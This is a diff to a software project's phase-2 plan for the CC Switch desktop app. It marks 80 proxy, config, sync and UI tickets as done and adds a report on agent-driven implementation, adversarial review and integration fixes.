@@ -44,86 +44,247 @@ This document is the cross-reviewed plan for development phase 2, which follows 
 
 | ID | Type | Pri | Effort | Title | Batch | Status |
 |---|---|---|---|---|---|---|
-| [PXC2-01](#pxc2-01) | security | P2 | M | Enforce a real request-body limit, return 413/400 instead of 500 for oversized or malformed client bodies, and cap decompressed sizes | C01 | planned |
-| [PXC2-06](#pxc2-06) | fix | P2 | S | Stop stripping underscore-prefixed keys from tool-call payloads and do private-key filtering plus canonicalization in one in-place pass | C04 | planned |
-| [PXC2-13](#pxc2-13) | test | P2 | M | Add server-level end-to-end loopback tests that drive the real ProxyServer router, handlers, forwarder and usage logging against mock upstreams | C04 | planned |
-| [PXC2-07](#pxc2-07) | refactor | P2 | M | Deduplicate handlers.rs: merge the Responses/compact handlers and share body-timeout, SSE-header and rebuilt-JSON-response helpers | C02 | planned |
-| [PXC2-04](#pxc2-04) | fix | P2 | M | Report mid-stream upstream errors and stream idle timeouts to the circuit breaker and provider health | C02 | planned |
-| [PXC2-R1](#pxc2-r1) | perf | P2 | L | Reuse upstream connections on the native-Claude raw path instead of a fresh TCP+TLS handshake per request | C05 | planned |
-| [PXC2-10](#pxc2-10) | perf | P2 | M | Stop the SSE usage collector from parsing and retaining every chunk, and measure first_token_ms from the first data event | C03 | planned |
-| [PXC2-08](#pxc2-08) | refactor | P2 | M | Unify usage-row writing, honor enable_logging for failed requests, truncate stored error text, and move request-log INSERTs off the async runtime | C03 | planned |
-| [PXC2-16](#pxc2-16) | refactor | P3 | M | Remove dead proxy modules and functions (response_handler, ProxySession/ClientFormat, HandlerConfig, ApiType, health.rs, unused helpers and parameters) | C03 | planned |
-| [PXT2-03](#pxt2-03) | fix | P1 | M | Keep index-less tool-call deltas separate in the Chat->Responses stream by sharing the Chat->Anthropic slot resolver | C06 | planned |
-| [PXT2-01](#pxt2-01) | fix | P2 | M | Fail closed on finish_reason "error" and in-band error objects in the non-streaming Chat->Anthropic and Chat->Responses converters | C06 | planned |
-| [PXT2-16](#pxt2-16) | refactor | P2 | M | Move the SSE-to-JSON fallback aggregators out of handlers.rs into providers/sse_aggregate.rs and reuse the shared Chat error detector | C01 | planned |
-| [PXT2-R1](#pxt2-r1) | fix | P2 | S | Treat response.incomplete as terminal and surface error events in the Responses SSE aggregator (Codex OAuth non-stream path) | C01 | planned |
-| [PXT2-12](#pxt2-12) | refactor | P3 | M | Introduce a shared Anthropic SSE event builder module and migrate streaming_responses.rs and streaming_gemini.rs to it | C07 | planned |
-| [PXT2-07](#pxt2-07) | fix | P2 | M | Stop the Gemini stream from merging distinct id-less function calls that arrive in separate chunks, and rectify each chunk's parts once | C07 | planned |
-| [PXT2-05](#pxt2-05) | fix | P2 | S | Merge every message_delta usage field and stop re-copying accumulated text in anthropic_sse_to_message_value | C06 | planned |
-| [SVP2-01](#svp2-01) | fix | P1 | M | Route every takeover-aware provider-to-live sync through one helper so import, settings toggles and the unified-session toggle also refresh the taken-over live file | C08 | planned |
-| [SVP2-03](#svp2-03) | fix | P2 | S | Keep universal-provider children's sort position, creation time and per-app meta (API format, cost multiplier, usage script) when the universal provider is re-synced | C09 | planned |
-| [SVP2-04](#svp2-04) | fix | P2 | M | Capture in-app Claude settings edits into the common config snippet before a takeover hot switch rewrites settings.json | C08 | planned |
-| [SVP2-08](#svp2-08) | perf | P2 | M | Run provider mutation commands on the blocking pool instead of the UI main thread | C09 | planned |
-| [SVP2-15](#svp2-15) | feature | P2 | M | Detect takeover drift (live config no longer routed to the proxy) and offer a one-click re-apply in the takeover toggle | C38 | planned |
-| [SVP2-12](#svp2-12) | refactor | P3 | S | Remove dead provider code: unused icon map module, ProviderService::extract_credentials and the non-persisting update_endpoint_last_used command chain | C09 | planned |
-| [SVP2-14](#svp2-14) | refactor | P2 | M | Split services/provider/mod.rs: move the 2.4K-line inline test module out and extract common-config, validation and universal-provider submodules | C34 | planned |
-| [SVP2-09](#svp2-09) | perf | P3 | S | Persist provider drag-sort with one targeted UPDATE transaction instead of full-row rewrites of every provider | C09 | planned |
-| [DB2-07](#db2-07) | fix | P1 | M | Stop session-log importers from re-importing usage for days that were already rolled up (Gemini/OpenCode resumed sessions, lost cursors) and sync before the first startup prune | C13 | planned |
-| [DB2-08](#db2-08) | fix | P1 | M | Normalize user-entered model pricing ids so custom prices actually match usage rows | C12 | planned |
-| [DB2-05](#db2-05) | perf | P1 | M | Write each session-log file's usage rows in one locked transaction (chunked) with cached pricing, and stop advancing cursors past failed inserts | C13 | planned |
-| [DB2-09](#db2-09) | perf | P2 | M | Make usage-cost backfill cheap: cache pricing misses, resolve distinct keys first and skip no-op updates | C12 | planned |
-| [DB2-16](#db2-16) | perf | P2 | S | Dump the sync export straight from the live connection instead of copying the whole database into memory | C11 | planned |
-| [DB2-01](#db2-01) | test | P2 | M | Add characterization tests for the usage query layer: filter matrix, pagination and cross-query invariants | C11 | planned |
-| [DB2-15](#db2-15) | test | P2 | S | Add a schema-equivalence test proving a database migrated from v1 matches a freshly created one | C11 | planned |
-| [CFG2-09](#cfg2-09) | fix | P1 | M | Env-conflict cleanup: parse each assignment word correctly so deleting one variable never deletes another variable or a command on the same line | C19 | planned |
-| [CFG2-R1](#cfg2-r1) | fix | P1 | M | Keep the live [mcp_servers] table when a provider switch or takeover rewrites Codex/Grok config.toml, so user-added servers and live-only keys are not deleted | C17 | planned |
-| [CFG2-01](#cfg2-01) | fix | P2 | M | Claude/Gemini MCP projection: edit mcpServers in place (keep order and unmanaged entries), skip no-op writes, read Gemini settings.json leniently, drop the legacy whole-map sync | C18 | planned |
-| [CFG2-11](#cfg2-11) | fix | P1 | S | Security: create new config files owner-only (0600) so credential-bearing files are never world-readable | C19 | planned |
-| [CFG2-R2](#cfg2-r2) | feature | P2 | S | Let users undo an env-conflict deletion: add a Restore action to the delete toast (wire the unused restore_env_backup command) | C19 | planned |
-| [CFG2-15](#cfg2-15) | test | P2 | M | MCP projection round-trip test matrix across all six apps with a documented per-app normalization table | C16 | planned |
-| [CFG2-13](#cfg2-13) | refactor | P3 | M | Remove the dead legacy ConfigService and dead Codex/config path helpers; retarget their tests to the live ProviderService paths | C17 | planned |
-| [CFG2-07](#cfg2-07) | fix | P2 | S | OpenCode config writes: keep the user's key order, serialize read-modify-write with a lock, skip no-op writes | C18 | planned |
-| [APP2-R1](#app2-r1) | security | P1 | S | Show the full MCP server definition (command + args, env names, cwd, URL, headers) in the deep-link MCP confirmation | C27 | planned |
-| [APP2-06](#app2-06) | fix | P2 | S | Keep the app alive when the log file target or the tray fails during setup, and exit on close when there is no tray | C20 | planned |
-| [APP2-14](#app2-14) | feature | P2 | M | Add an opt-in 'use lightweight mode when closing to tray' setting | C20 | planned |
-| [APP2-02](#app2-02) | refactor | P3 | S | Replace four recursive session-file walkers with one cycle-safe, depth-bounded helper | C21 | planned |
-| [APP2-03](#app2-03) | perf | P2 | M | Cache parsed session metadata by (path, size, mtime) so reopening the session manager does not re-read every file | C21 | planned |
-| [SYN2-R2](#syn2-r2) | fix | P2 | M | Skills: stop deleting same-named folders that CC Switch did not create in apps where the skill is not enabled | C22 | planned |
-| [SYN2-03](#syn2-03) | fix | P2 | M | Sync download: swap the skills SSOT through its symlink target and a private backup name (no more skills.bak deletion) | C23 | planned |
-| [SYN2-01](#syn2-01) | security | P2 | M | Harden skill repo/ZIP extraction: zip-slip, size and entry caps, symlink cycles, off-runtime extraction | C22 | planned |
-| [SYN2-12](#syn2-12) | feature | P2 | M | Auto-sync: retry transient upload failures with backoff instead of dropping the change | C24 | planned |
-| [SYN2-R1](#syn2-r1) | fix | P2 | S | Show the post-download sync warning instead of a plain success toast after WebDAV/S3 downloads | C24 | planned |
-| [SYN2-05](#syn2-05) | fix | P2 | S | Fix 'import skills from apps': validate directory names, copy atomically, link into newly enabled apps, preselect OpenClaw | C22 | planned |
-| [SYN2-15](#syn2-15) | refactor | P3 | M | Share a usage HTTP helper: truncate error bodies and make balance parsers unit-testable | C24 | planned |
-| [SYN2-14](#syn2-14) | feature | P3 | M | Export installed skills as a ZIP that can be re-imported with 'Install from ZIP' | C23 | planned |
-| [FEP2-01](#fep2-01) | fix | P1 | M | Re-sync OpenCode/OpenClaw/Hermes form fields from JSON-editor edits and make the OpenClaw User-Agent toggle touch only the User-Agent header | C25 | planned |
-| [FEP2-14](#fep2-14) | feature | P3 | S | Let provider search match configured model IDs and show the number of matches | C26 | planned |
-| [FEP2-08](#fep2-08) | refactor | P2 | M | Extract a ProviderKeyField component and providerKey helpers from ProviderForm's triplicated OpenCode/OpenClaw/Hermes blocks | C25 | planned |
-| [FEP2-13](#fep2-13) | feature | P2 | M | Ask before discarding unsaved edits when closing the Add/Edit provider panel | C25 | planned |
-| [FEP2-07](#fep2-07) | perf | P2 | S | Make provider drag reordering optimistic with rollback, and use ja-JP collation for the name tie-break | C26 | planned |
-| [FEP2-16](#fep2-16) | test | P2 | S | Add a provider-preset invariant test suite covering all app preset lists (including a hidden-preset tripwire) | C26 | planned |
-| [FEA2-01](#fea2-01) | fix | P1 | M | Show the real error text in proxy-settings toasts, drop duplicate toasts and use one app-label helper | C28 | planned |
-| [FEA2-03](#fea2-03) | perf | P2 | M | Stop re-rendering the whole App on every 2 s proxy-status poll and prune dead useProxyStatus members | C28 | planned |
-| [FEA2-07](#fea2-07) | perf | P2 | M | Throttle and narrow usage-dashboard invalidations and de-duplicate profile-apply invalidations | C29 | planned |
-| [FEA2-04](#fea2-04) | feature | P2 | M | Show circuit-breaker health and a Reset button for each provider in the failover queue | C28 | planned |
-| [FEA2-05](#fea2-05) | feature | P2 | M | Export a session transcript as Markdown (save via native dialog or copy to clipboard) | C30 | planned |
-| [FEA2-16](#fea2-16) | feature | P3 | M | Add a search filter to the MCP server list and the installed-skills list | C30 | planned |
-| [FEA2-09](#fea2-09) | refactor | P2 | M | Extract App.tsx event bridges and window chrome into hooks, fix the onResized listener leak and remove dead views | C35 | planned |
-| [FEA2-12](#fea2-12) | fix | P2 | S | Keep unsaved Hermes memory edits when switching between the Memory and User tabs | C30 | planned |
-| [QA2-01](#qa2-01) | security | P3 | S | Remove the 11 legacy copilot_* auth/token IPC commands superseded by auth_*, including copilot_get_token which hands the raw GitHub Copilot token to the webview | C36 | planned |
-| [QA2-R1](#qa2-r1) | perf | P2 | S | Build cc_switch_lib as an rlib only on desktop (drop the mobile-only staticlib/cdylib crate types) | C33 | planned |
-| [QA2-02](#qa2-02) | refactor | P2 | M | Delete 10 registered-but-dead Tauri commands (incl. get_upstream_proxy_status) and assert every registered command is reachable from a used invoke() wrapper | C36 | planned |
-| [QA2-08](#qa2-08) | fix | P2 | S | Make the Rust integration tests independent of root privileges and of a previous test's panic | C33 | planned |
-| [FTR2-03](#ftr2-03) | feature | P1 | M | Show a session's token usage and estimated cost in the Session Manager (Claude Code, Codex, Gemini CLI) | C14 | planned |
-| [FTR2-12](#ftr2-12) | feature | P1 | M | List models seen in usage logs that have no pricing and add their price in one click | C14 | planned |
-| [FTR2-10](#ftr2-10) | feature | P1 | M | Import several MCP servers at once by pasting an mcpServers JSON block | C31 | planned |
-| [FTR2-01](#ftr2-01) | feature | P2 | M | Show each provider's spend today / this month on provider cards (one batched query) and replace the dead check_provider_limits command | C15 | planned |
-| [FTR2-R1](#ftr2-r1) | feature | P2 | S | Let users set daily/monthly spend limits per provider in the provider form (Claude, Codex, Gemini) | C37 | planned |
-| [FTR2-09](#ftr2-09) | feature | P2 | S | Request log: filter by status class (errors only, 4xx, 5xx) and search model / error text | C15 | planned |
-| [FTR2-05](#ftr2-05) | feature | P2 | S | Let provider deep links without an API key be completed in the import dialog | C27 | planned |
-| [FTR2-13](#ftr2-13) | feature | P2 | M | Add 'Open log folder' and 'Copy diagnostics' (redacted) to Settings for bug reports | C31 | planned |
-| [FTR2-07](#ftr2-07) | feature | P2 | S | Copy a prompt to other apps (CLAUDE.md -> AGENTS.md / GEMINI.md) from the Prompts panel | C27 | planned |
-| [FTR2-08](#ftr2-08) | feature | P2 | M | Projects: show what each project contains (with missing items) and allow duplicating a project | C32 | planned |
+| [PXC2-01](#pxc2-01) | security | P2 | M | Enforce a real request-body limit, return 413/400 instead of 500 for oversized or malformed client bodies, and cap decompressed sizes | C01 | done (review approved) |
+| [PXC2-06](#pxc2-06) | fix | P2 | S | Stop stripping underscore-prefixed keys from tool-call payloads and do private-key filtering plus canonicalization in one in-place pass | C04 | done (review added fixes) |
+| [PXC2-13](#pxc2-13) | test | P2 | M | Add server-level end-to-end loopback tests that drive the real ProxyServer router, handlers, forwarder and usage logging against mock upstreams | C04 | done (review approved) |
+| [PXC2-07](#pxc2-07) | refactor | P2 | M | Deduplicate handlers.rs: merge the Responses/compact handlers and share body-timeout, SSE-header and rebuilt-JSON-response helpers | C02 | done (review approved) |
+| [PXC2-04](#pxc2-04) | fix | P2 | M | Report mid-stream upstream errors and stream idle timeouts to the circuit breaker and provider health | C02 | done (review approved) |
+| [PXC2-R1](#pxc2-r1) | perf | P2 | L | Reuse upstream connections on the native-Claude raw path instead of a fresh TCP+TLS handshake per request | C05 | done (review approved) |
+| [PXC2-10](#pxc2-10) | perf | P2 | M | Stop the SSE usage collector from parsing and retaining every chunk, and measure first_token_ms from the first data event | C03 | done (review approved) |
+| [PXC2-08](#pxc2-08) | refactor | P2 | M | Unify usage-row writing, honor enable_logging for failed requests, truncate stored error text, and move request-log INSERTs off the async runtime | C03 | done (review approved) |
+| [PXC2-16](#pxc2-16) | refactor | P3 | M | Remove dead proxy modules and functions (response_handler, ProxySession/ClientFormat, HandlerConfig, ApiType, health.rs, unused helpers and parameters) | C03 | done (review approved) |
+| [PXT2-03](#pxt2-03) | fix | P1 | M | Keep index-less tool-call deltas separate in the Chat->Responses stream by sharing the Chat->Anthropic slot resolver | C06 | done (review approved) |
+| [PXT2-01](#pxt2-01) | fix | P2 | M | Fail closed on finish_reason "error" and in-band error objects in the non-streaming Chat->Anthropic and Chat->Responses converters | C06 | done (review approved) |
+| [PXT2-16](#pxt2-16) | refactor | P2 | M | Move the SSE-to-JSON fallback aggregators out of handlers.rs into providers/sse_aggregate.rs and reuse the shared Chat error detector | C01 | done (review approved) |
+| [PXT2-R1](#pxt2-r1) | fix | P2 | S | Treat response.incomplete as terminal and surface error events in the Responses SSE aggregator (Codex OAuth non-stream path) | C01 | done (review added fixes) |
+| [PXT2-12](#pxt2-12) | refactor | P3 | M | Introduce a shared Anthropic SSE event builder module and migrate streaming_responses.rs and streaming_gemini.rs to it | C07 | done (review added fixes) |
+| [PXT2-07](#pxt2-07) | fix | P2 | M | Stop the Gemini stream from merging distinct id-less function calls that arrive in separate chunks, and rectify each chunk's parts once | C07 | done (review added fixes) |
+| [PXT2-05](#pxt2-05) | fix | P2 | S | Merge every message_delta usage field and stop re-copying accumulated text in anthropic_sse_to_message_value | C06 | done (review approved) |
+| [SVP2-01](#svp2-01) | fix | P1 | M | Route every takeover-aware provider-to-live sync through one helper so import, settings toggles and the unified-session toggle also refresh the taken-over live file | C08 | done (review approved) |
+| [SVP2-03](#svp2-03) | fix | P2 | S | Keep universal-provider children's sort position, creation time and per-app meta (API format, cost multiplier, usage script) when the universal provider is re-synced | C09 | done, ported to the integration branch (review approved) |
+| [SVP2-04](#svp2-04) | fix | P2 | M | Capture in-app Claude settings edits into the common config snippet before a takeover hot switch rewrites settings.json | C08 | done (review approved) |
+| [SVP2-08](#svp2-08) | perf | P2 | M | Run provider mutation commands on the blocking pool instead of the UI main thread | C09 | done, ported to the integration branch (review approved) |
+| [SVP2-15](#svp2-15) | feature | P2 | M | Detect takeover drift (live config no longer routed to the proxy) and offer a one-click re-apply in the takeover toggle | C38 | done (review added fixes) |
+| [SVP2-12](#svp2-12) | refactor | P3 | S | Remove dead provider code: unused icon map module, ProviderService::extract_credentials and the non-persisting update_endpoint_last_used command chain | C09 | done, ported to the integration branch (review approved) |
+| [SVP2-14](#svp2-14) | refactor | P2 | M | Split services/provider/mod.rs: move the 2.4K-line inline test module out and extract common-config, validation and universal-provider submodules | C34 | done (review approved) |
+| [SVP2-09](#svp2-09) | perf | P3 | S | Persist provider drag-sort with one targeted UPDATE transaction instead of full-row rewrites of every provider | C09 | done, ported to the integration branch (review approved) |
+| [DB2-07](#db2-07) | fix | P1 | M | Stop session-log importers from re-importing usage for days that were already rolled up (Gemini/OpenCode resumed sessions, lost cursors) and sync before the first startup prune | C13 | done (review added fixes) |
+| [DB2-08](#db2-08) | fix | P1 | M | Normalize user-entered model pricing ids so custom prices actually match usage rows | C12 | done (review added fixes) |
+| [DB2-05](#db2-05) | perf | P1 | M | Write each session-log file's usage rows in one locked transaction (chunked) with cached pricing, and stop advancing cursors past failed inserts | C13 | done (review approved) |
+| [DB2-09](#db2-09) | perf | P2 | M | Make usage-cost backfill cheap: cache pricing misses, resolve distinct keys first and skip no-op updates | C12 | done (review added fixes) |
+| [DB2-16](#db2-16) | perf | P2 | S | Dump the sync export straight from the live connection instead of copying the whole database into memory | C11 | done (review approved) |
+| [DB2-01](#db2-01) | test | P2 | M | Add characterization tests for the usage query layer: filter matrix, pagination and cross-query invariants | C11 | done (review added fixes) |
+| [DB2-15](#db2-15) | test | P2 | S | Add a schema-equivalence test proving a database migrated from v1 matches a freshly created one | C11 | done (review approved) |
+| [CFG2-09](#cfg2-09) | fix | P1 | M | Env-conflict cleanup: parse each assignment word correctly so deleting one variable never deletes another variable or a command on the same line | C19 | done (review added fixes) |
+| [CFG2-R1](#cfg2-r1) | fix | P1 | M | Keep the live [mcp_servers] table when a provider switch or takeover rewrites Codex/Grok config.toml, so user-added servers and live-only keys are not deleted | C17 | done (review added fixes) |
+| [CFG2-01](#cfg2-01) | fix | P2 | M | Claude/Gemini MCP projection: edit mcpServers in place (keep order and unmanaged entries), skip no-op writes, read Gemini settings.json leniently, drop the legacy whole-map sync | C18 | done (review approved) |
+| [CFG2-11](#cfg2-11) | fix | P1 | S | Security: create new config files owner-only (0600) so credential-bearing files are never world-readable | C19 | done (review approved) |
+| [CFG2-R2](#cfg2-r2) | feature | P2 | S | Let users undo an env-conflict deletion: add a Restore action to the delete toast (wire the unused restore_env_backup command) | C19 | done (review approved) |
+| [CFG2-15](#cfg2-15) | test | P2 | M | MCP projection round-trip test matrix across all six apps with a documented per-app normalization table | C16 | done (review approved) |
+| [CFG2-13](#cfg2-13) | refactor | P3 | M | Remove the dead legacy ConfigService and dead Codex/config path helpers; retarget their tests to the live ProviderService paths | C17 | done (review approved) |
+| [CFG2-07](#cfg2-07) | fix | P2 | S | OpenCode config writes: keep the user's key order, serialize read-modify-write with a lock, skip no-op writes | C18 | done (review added fixes) |
+| [APP2-R1](#app2-r1) | security | P1 | S | Show the full MCP server definition (command + args, env names, cwd, URL, headers) in the deep-link MCP confirmation | C27 | done (review added fixes) |
+| [APP2-06](#app2-06) | fix | P2 | S | Keep the app alive when the log file target or the tray fails during setup, and exit on close when there is no tray | C20 | done, ported to the integration branch (review approved) |
+| [APP2-14](#app2-14) | feature | P2 | M | Add an opt-in 'use lightweight mode when closing to tray' setting | C20 | done, ported to the integration branch (review added fixes) |
+| [APP2-02](#app2-02) | refactor | P3 | S | Replace four recursive session-file walkers with one cycle-safe, depth-bounded helper | C21 | done, ported to the integration branch (review added fixes) |
+| [APP2-03](#app2-03) | perf | P2 | M | Cache parsed session metadata by (path, size, mtime) so reopening the session manager does not re-read every file | C21 | done, ported to the integration branch (review approved) |
+| [SYN2-R2](#syn2-r2) | fix | P2 | M | Skills: stop deleting same-named folders that CC Switch did not create in apps where the skill is not enabled | C22 | done (review added fixes) |
+| [SYN2-03](#syn2-03) | fix | P2 | M | Sync download: swap the skills SSOT through its symlink target and a private backup name (no more skills.bak deletion) | C23 | done (review added fixes) |
+| [SYN2-01](#syn2-01) | security | P2 | M | Harden skill repo/ZIP extraction: zip-slip, size and entry caps, symlink cycles, off-runtime extraction | C22 | done (review added fixes) |
+| [SYN2-12](#syn2-12) | feature | P2 | M | Auto-sync: retry transient upload failures with backoff instead of dropping the change | C24 | done (review approved) |
+| [SYN2-R1](#syn2-r1) | fix | P2 | S | Show the post-download sync warning instead of a plain success toast after WebDAV/S3 downloads | C24 | done (review approved) |
+| [SYN2-05](#syn2-05) | fix | P2 | S | Fix 'import skills from apps': validate directory names, copy atomically, link into newly enabled apps, preselect OpenClaw | C22 | done (review added fixes) |
+| [SYN2-15](#syn2-15) | refactor | P3 | M | Share a usage HTTP helper: truncate error bodies and make balance parsers unit-testable | C24 | done (review approved) |
+| [SYN2-14](#syn2-14) | feature | P3 | M | Export installed skills as a ZIP that can be re-imported with 'Install from ZIP' | C23 | done (review approved) |
+| [FEP2-01](#fep2-01) | fix | P1 | M | Re-sync OpenCode/OpenClaw/Hermes form fields from JSON-editor edits and make the OpenClaw User-Agent toggle touch only the User-Agent header | C25 | done (review approved) |
+| [FEP2-14](#fep2-14) | feature | P3 | S | Let provider search match configured model IDs and show the number of matches | C26 | done (review added fixes) |
+| [FEP2-08](#fep2-08) | refactor | P2 | M | Extract a ProviderKeyField component and providerKey helpers from ProviderForm's triplicated OpenCode/OpenClaw/Hermes blocks | C25 | done (review approved) |
+| [FEP2-13](#fep2-13) | feature | P2 | M | Ask before discarding unsaved edits when closing the Add/Edit provider panel | C25 | done (review added fixes) |
+| [FEP2-07](#fep2-07) | perf | P2 | S | Make provider drag reordering optimistic with rollback, and use ja-JP collation for the name tie-break | C26 | done (review approved) |
+| [FEP2-16](#fep2-16) | test | P2 | S | Add a provider-preset invariant test suite covering all app preset lists (including a hidden-preset tripwire) | C26 | done (review approved) |
+| [FEA2-01](#fea2-01) | fix | P1 | M | Show the real error text in proxy-settings toasts, drop duplicate toasts and use one app-label helper | C28 | done (review approved) |
+| [FEA2-03](#fea2-03) | perf | P2 | M | Stop re-rendering the whole App on every 2 s proxy-status poll and prune dead useProxyStatus members | C28 | done (review approved) |
+| [FEA2-07](#fea2-07) | perf | P2 | M | Throttle and narrow usage-dashboard invalidations and de-duplicate profile-apply invalidations | C29 | done (review added fixes) |
+| [FEA2-04](#fea2-04) | feature | P2 | M | Show circuit-breaker health and a Reset button for each provider in the failover queue | C28 | done (review approved) |
+| [FEA2-05](#fea2-05) | feature | P2 | M | Export a session transcript as Markdown (save via native dialog or copy to clipboard) | C30 | done (review added fixes) |
+| [FEA2-16](#fea2-16) | feature | P3 | M | Add a search filter to the MCP server list and the installed-skills list | C30 | done (review added fixes) |
+| [FEA2-09](#fea2-09) | refactor | P2 | M | Extract App.tsx event bridges and window chrome into hooks, fix the onResized listener leak and remove dead views | C35 | done (review approved) |
+| [FEA2-12](#fea2-12) | fix | P2 | S | Keep unsaved Hermes memory edits when switching between the Memory and User tabs | C30 | done (review approved) |
+| [QA2-01](#qa2-01) | security | P3 | S | Remove the 11 legacy copilot_* auth/token IPC commands superseded by auth_*, including copilot_get_token which hands the raw GitHub Copilot token to the webview | C36 | done (review approved) |
+| [QA2-R1](#qa2-r1) | perf | P2 | S | Build cc_switch_lib as an rlib only on desktop (drop the mobile-only staticlib/cdylib crate types) | C33 | done, ported to the integration branch (review approved) |
+| [QA2-02](#qa2-02) | refactor | P2 | M | Delete 10 registered-but-dead Tauri commands (incl. get_upstream_proxy_status) and assert every registered command is reachable from a used invoke() wrapper | C36 | done (review approved) |
+| [QA2-08](#qa2-08) | fix | P2 | S | Make the Rust integration tests independent of root privileges and of a previous test's panic | C33 | done, ported to the integration branch (review approved) |
+| [FTR2-03](#ftr2-03) | feature | P1 | M | Show a session's token usage and estimated cost in the Session Manager (Claude Code, Codex, Gemini CLI) | C14 | done (review added fixes) |
+| [FTR2-12](#ftr2-12) | feature | P1 | M | List models seen in usage logs that have no pricing and add their price in one click | C14 | done (review added fixes) |
+| [FTR2-10](#ftr2-10) | feature | P1 | M | Import several MCP servers at once by pasting an mcpServers JSON block | C31 | done (review approved) |
+| [FTR2-01](#ftr2-01) | feature | P2 | M | Show each provider's spend today / this month on provider cards (one batched query) and replace the dead check_provider_limits command | C15 | done (review added fixes) |
+| [FTR2-R1](#ftr2-r1) | feature | P2 | S | Let users set daily/monthly spend limits per provider in the provider form (Claude, Codex, Gemini) | C37 | done (review added fixes) |
+| [FTR2-09](#ftr2-09) | feature | P2 | S | Request log: filter by status class (errors only, 4xx, 5xx) and search model / error text | C15 | done (review added fixes) |
+| [FTR2-05](#ftr2-05) | feature | P2 | S | Let provider deep links without an API key be completed in the import dialog | C27 | done (review approved) |
+| [FTR2-13](#ftr2-13) | feature | P2 | M | Add 'Open log folder' and 'Copy diagnostics' (redacted) to Settings for bug reports | C31 | done (review added fixes) |
+| [FTR2-07](#ftr2-07) | feature | P2 | S | Copy a prompt to other apps (CLAUDE.md -> AGENTS.md / GEMINI.md) from the Prompts panel | C27 | done (review approved) |
+| [FTR2-08](#ftr2-08) | feature | P2 | M | Projects: show what each project contains (with missing items) and allow duplicating a project | C32 | done, ported to the integration branch (review approved) |
+
+## Implementation report
+
+All 80 tickets were implemented on branch `claude/charming-dirac-sr13q9`, starting from the phase-1 tip
+(`64554ca`). For each batch, an implementer agent worked in an isolated git worktree, then a separate
+adversarial reviewer agent re-ran the checks and fixed or reverted what it found. No ticket was skipped or
+reverted: 80 of 80 are done.
+
+### How it was executed
+
+- **37 batches.** 32 batches ran in eight parallel lanes. Five final-wave batches (C34–C38) needed the fully
+  integrated tree: the IPC/command guards, module reachability, CI and the last QA tickets. A chained batch
+  started from its predecessor's reviewed branch (`impl/<batch>`), so dependent tickets built on reviewed code.
+- **Per-batch review.** 14 batches were approved as implemented and 23 received reviewer fix commits. Per
+  ticket, 50 were approved unchanged and 30 needed review fixes; nine of the approved and two of the fixed
+  tickets were in ported batches.
+- **Wrong-base recovery.** Worktrees are created from `origin/main` (`613fef7`), which does not contain
+  phase 1. Five batches (C09, C20, C21, C32, C33) were built on that base. Their branches were never merged:
+  they were ported onto the integration branch as C09p, C20p, C21p, C32p and C33p and reviewed again there.
+  After this, every implementer brief starts with `git reset --hard claude/charming-dirac-sr13q9` and an
+  ancestry check against `64554ca`. The merge script also refuses any branch that does not contain
+  `64554ca`.
+- **Integration.** Every reviewed batch was merged with `--no-ff` (`merge(<batch>): …`): 46 merge commits,
+  including the nine fix batches. The tree was re-checked as it grew (Rust lib tests, typecheck, vitest).
+  Nine merges were resolved by hand. All were conflicts between sibling batches, and each is described in its
+  merge commit:
+  - `src/lib/api/profiles.ts` (C32p)
+  - forwarder imports (C01)
+  - takeover-aware provider projection (C17)
+  - skills panel test (C23)
+  - `services/mod.rs` and MCP command tests (C31)
+  - forwarder test mock (C02)
+  - locales, query keys and MSW handlers (C14, then C15). C15 applies FTR2-01's replacement of
+    `check_provider_limits` with `get_provider_spend_overview`.
+  - Gemini session importer (FX8 × FX6), which combines FTR-01's proxy-row claim with DB-2's chunked,
+    cursor-in-transaction writes.
+- **Integrator commits** (outside any batch):
+  - `571c9ad`: the MCP round-trip test now uses the infallible test mutex introduced by QA2-08.
+  - `95274a0`: a test-only import is gated on `unix` so Windows clippy stays clean.
+
+### Final integration review
+
+After all 37 batches were merged, 12 area reviewers looked for what per-batch review cannot see:
+cross-batch interactions, merge damage, acceptance criteria that no longer hold at HEAD, and genuine bugs.
+The areas were proxy transforms, proxy core, proxy & provider service, database & usage, config writers,
+app shell, cloud sync & skills, frontend providers, frontend app, product features, QA, and a cross-cutting
+audit. Every finding was checked by two independent adversarial verifiers (a *reproduce* lens and an
+*intent & scope* lens), with a tie-breaker for split findings.
+
+- **28 findings raised.** 19 were confirmed by both verifiers; 17 are unique after de-duplication (X-2
+  duplicates PXC-01 and X-3 duplicates PXT-01). All 17 were fixed in fix batches FX1–FX7.
+- **9 findings split the verifiers.**
+  - 4 were fixed anyway in FX8: DB-2, PXC-04, SYN-4 and FEA-02.
+  - 2 are documented follow-ups: SVP-1 and FEP-2 (below).
+  - FEA-01 was refuted by the reproduce lens.
+  - FTR-02 and CFG-03 were refuted by both lenses.
+- **2 known bugs.** DB2-01's query-oracle tests deliberately pinned two existing defects as `KNOWN`. Both
+  were fixed in FX9 and their pins were turned into regression tests (DB-K1, DB-K2).
+
+Highlights:
+- The usage request-detail view loads again. `get_request_detail` failed on every call with an ambiguous
+  `created_at` column (DB-K1).
+- A URL-safe base64 MCP deep link no longer shows an empty preview while Import silently installs the
+  servers. The preview now decodes like the backend, and Import is blocked when the preview fails (APP-01).
+- Hourly usage trends count rolled-up days, so short windows agree with the summary (DB-K2).
+- The non-stream Chat SSE fallback no longer merges parallel index-less tool calls (PXT-01).
+- A non-stream response that succeeds upstream but fails to transform is now logged with usage and an error
+  row (X-1).
+- Proxied Gemini CLI sessions show their usage. The importer now claims the matching proxy row for the
+  session instead of dropping the message (FTR-01).
+- A failing auto-backup no longer stops log pruning and rollups (DB-1).
+- Env-variable Undo restores the exact original assignment, and deletion refuses a value that changed since
+  the scan (CFG-01, CFG-02).
+- A `null` model entry typed in the JSON editor no longer crashes the app (FEP-1).
+- Skills sync:
+  - symlinked OpenClaw skill folders survive an import;
+  - stale copies of skills disabled on another device are removed;
+  - a manual download cancels pending auto-uploads (SYN-1–SYN-3).
+- The Gemini importer keeps its cursor when an insert fails, so messages are retried instead of lost
+  (DB-2).
+
+All final-review fixes. Each was implemented in an isolated worktree, then adversarially reviewed:
+
+| Finding | Severity | Batch | Problem (short) | Status | Commits |
+|---|---|---|---|---|---|
+| PXT-01 | medium | FX1 | Non-stream Chat SSE fallback aggregator still places index-less tool calls by array position, so parallel calls are merged or corrupted. Both stream converters now share resolve_chat_tool_slot and keep the same calls separate. | done | cdfa6c8 |
+| PXC-02 | low | FX1 | First-and-last usage retention loses the upstream model for OpenAI chat streams that send usage:null in each chunk and no model in the final usage chunk | done | 3eb2aa9 |
